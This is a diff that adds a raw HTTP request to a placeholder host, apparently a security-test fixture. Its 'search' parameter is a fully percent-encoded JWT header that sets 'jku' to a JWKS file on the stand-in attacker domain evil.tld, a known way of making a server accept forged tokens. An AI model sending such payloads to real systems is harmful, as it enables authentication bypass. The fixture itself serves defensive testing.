@@ -1,0 +1,4 @@
+GET /a?search=%7B%22%6A%6B%75%22%3A%22%68%74%74%70%73%3A%2F%2F%65%76%69%6C%2E%74%6C%64%2F%6A%77%6B%73%2E%6A%73%6F%6E%22%2C%22%61%6C%67%22%3A%22%52%53%32%35%36%22%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
